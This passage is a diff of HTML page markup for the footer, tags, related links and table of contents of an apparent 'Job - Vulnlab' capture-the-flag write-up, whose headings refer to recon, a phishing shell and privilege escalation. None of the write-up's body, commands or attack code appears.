aria-label="Search articles and sections" maxlength="80" placeholder="Search articles and sections…" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script defer src="/js/search/local-search.js?v=5.7.2"></script></div></div></body></html>
+
+      </div>
+
+      <footer class="post-foot">
+        
+          <ul class="chips chips-lg"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/windows/">#windows</a></li><li><a href="/tags/libreoffice-macro/">#libreoffice macro</a></li><li><a href="/tags/phishing/">#phishing</a></li><li><a href="/tags/seimpersonateprivilege/">#seimpersonateprivilege</a></li></ul>
+        
+
+        
+          <section class="license">
+            <div class="license-row"><span>Author</span><strong>serioton</strong></div>
+            <div class="license-row"><span>Link</span>
+              <a class="license-link" href="https://seriotonctf.github.io/Job-Vulnlab/">https://seriotonctf.github.io/Job-Vulnlab/</a>
+              <button type="button" class="mini-btn" aria-label="Copy link" data-copy-text="https://seriotonctf.github.io/Job-Vulnlab/" data-done="Copied"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><rect width="14" height="14" x="8" y="8" rx="2" ry="2" /><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2" /></svg><span>Copy link</span></button>
+            </div>
+            <div class="license-row"><span>License</span><p>Shared under <a target="_blank" href="https://creativecommons.org/licenses/by-nc-sa/4.0/" rel="license noopener noopener">CC BY-NC-SA 4.0</a> unless noted otherwise.</p></div>
+          </section>
+        
+
+        
+          <nav class="adjacent" aria-label="More posts">
+            
+              <a class="adjacent-link" href="/Slonik-Vulnlab/" rel="prev" style="--h: 307">
+                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Newer</span>
+                <span class="adjacent-title">Slonik - Vulnlab</span>
+              </a>
+            
+            
+              <a class="adjacent-link is-next" href="/Media-Vulnlab/" rel="next" style="--h: 289">
+                <span class="adjacent-dir">Older <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
+                <span class="adjacent-title">Media - Vulnlab</span>
+              </a>
+            
+          </nav>
+        
+
+        
+          <section class="related">
+            <h2 class="section-label">Keep reading</h2>
+            <div class="related-grid">
+              
+                <a class="related-card" href="/Media-Vulnlab/" style="--h: 289">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/media-vulnlab.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">Media - Vulnlab</span>
+                  <time datetime="2023-10-19T18:08:57.000Z">Oct 19, 2023</time>
+                </a>
+              
+                <a class="related-card" href="/Escape-Vulnlab/" style="--h: 174">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/escape-vulnlab.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">Escape - Vulnlab</span>
+                  <time datetime="2024-05-28T18:57:00.000Z">May 28, 2024</time>
+                </a>
+              
+                <a class="related-card" href="/Lock-Vulnlab/" style="--h: 244">
+                  <span class="related-cover">
+
+
+  <img class="cover-img" src="/img/thumbnails/lock-vulnlab.svg" alt="" loading="lazy" decoding="async">
+
+</span>
+                  <span class="related-title">Lock - Vulnlab</span>
+                  <time datetime="2024-01-20T18:44:31.000Z">Jan 20, 2024</time>
+                </a>
+              
+            </div>
+          </section>
+        
+
+        
+
+      </footer>
+    </div>
+
+    
+      
+      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
+      <div class="toc-backdrop" data-toc-close></div>
+      <div class="post-side" id="toc" data-toc-panel>
+        <nav class="toc-box" data-toc aria-label="On this page">
+          <div class="toc-head">
+            <p class="section-label"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg> On this page</p>
+            <button class="icon-btn toc-x" type="button" data-toc-close aria-label="Close contents"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M18 6 6 18" /><path d="m6 6 12 12" /></svg></button>
+          </div>
+          <div class="toc-scroll" data-toc-scroll>
+            <div class="toc-inner" data-toc-inner>
+              <div class="toc-track" aria-hidden="true"><span data-toc-bar></span></div>
+              <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#Recon"><span class="toc-text">Recon</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-text">NMAP</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Web"><span class="toc-text">Web</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Shell-as-jack-black"><span class="toc-text">Shell as jack.black</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PrivEsc"><span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-apppool-defaultapppool"><span class="toc-text">Shell as apppool\defaultapppool</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-system"><span class="toc-text">Shell as system</span></a></li></ol></li></ol>
+            </div>
+          </div>
+        </nav>
+      </div>
+    
+  </div>
+</article>
+
+  </main>
+  
+<footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-brand">
+      
+<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
+  <defs>
+    <linearGradient id="wing-sheen-f" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="var(--sheen-a)"/>
+      <stop offset=".55" stop-color="var(--sheen-b)"/>
+      <stop offset="1" stop-color="var(--sheen-c)"/>
+    </linearGradient>
+  </defs>
+  <g fill="url(#wing-sheen-f)">
+    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
+    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
+    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
+    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
+  </g>
+  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
+</svg>
+
+      <p>&copy; 2023–2026 serioton</p>
+    </div>
+    
+  </div>
+</footer>
+<button class="to-top" type="button" data-to-top aria-label="Back to top">
+  <svg class="to-top-ring" viewBox="0 0 40 40" aria-hidden="true"><circle cx="20" cy="20" r="18"/><circle class="to-top-fill" cx="20" cy="20" r="18" data-top-ring/></svg>
+  <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m5 12 7-7 7 7" /><path d="M12 19V5" /></svg>
+</button>
+
+  <div class="search" data-search hidden
+     data-index="/search.json"
+     data-empty="Type to search. Try a title, a tag, or a phrase from a post." data-none="No posts match “{q}”. Check the spelling or try a shorter phrase."
+     data-loading="Loading the index…" data-error="The search index could not be loaded.">
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-label="Search">
+    <div class="search-field">
+      <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
+      <input type="search" role="combobox" aria-expanded="true" aria-label="Search" placeholder="Search posts, tags and pages" autocomplete="off" spellcheck="false"
+             aria-controls="search-results" aria-autocomplete="list" data-search-input>
+      <button type="button" class="search-esc" data-search-close>Esc</button>
+    </div>
+    <div class="search-results" id="search-results" role="listbox" data-search-results>
+      <p class="search-hint">Type to search. Try a title, a tag, or a phrase from a post.</p>
+    </div>
+    <div class="search-foot" aria-hidden="true">
+      <span><kbd>↑</kbd><kbd>↓</kbd> to move</span>
+      <span><kbd>↵</kbd> to open</span>
+      <span><kbd>Esc</kbd> to close</span>
+    </div>
+  </div>
+</div>
+
+  
+<script src="/js/morpho.js" defer></script>
+
+
+
+</body>
+</html>
